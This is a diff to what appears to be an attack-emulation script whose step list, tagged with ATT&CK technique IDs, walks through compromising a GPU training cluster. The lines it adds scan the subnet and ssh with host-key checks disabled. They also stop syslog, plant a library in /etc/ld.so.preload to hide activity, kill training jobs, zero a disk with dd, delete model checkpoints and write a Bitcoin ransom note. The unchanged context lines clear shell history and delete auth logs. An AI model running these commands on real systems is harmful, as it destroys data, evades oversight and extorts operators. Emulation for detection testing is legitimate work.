@@ -104,6 +104,20 @@ STEPS = [
     ("bait: read the backup notes, then open the link on the attacker's own laptop", [
         ("cat /home/mlops/admin_backup_notes.txt", ""),
     ]),
+    ("lateral movement: scan the cluster, hop to the next GPU node", [
+        ("nmap -sn 10.10.0.0/24", "T1046"),
+        ("ssh -o StrictHostKeyChecking=no mlops@dgx-h100-03 hostname", "T1021.004"),
+    ]),
+    ("defense evasion: hide a rootkit, blind the monitoring", [
+        ("systemctl stop rsyslog", "T1685"),
+        (f"echo /tmp/.x{T}/libhide.so > /etc/ld.so.preload", "T1574.006"),
+    ]),
+    ("impact: kill the training run, wipe the disk, leave a ransom note", [
+        ("pkill -9 -f train.py", "T1489"),
+        ("dd if=/dev/zero of=/dev/nvme0n1 bs=1M count=100", "T1485"),
+        ("rm -rf /data/checkpoints/llama3-70b", "T1485"),
+        ('echo "Your models are encrypted. Pay 40 BTC to restore." > /root/README_RESTORE.txt', ""),
+    ]),
     ("cover tracks", [
         ("history -c", "T1070.003"),
         ("rm -rf /var/log/auth.log", "T1070.002"),
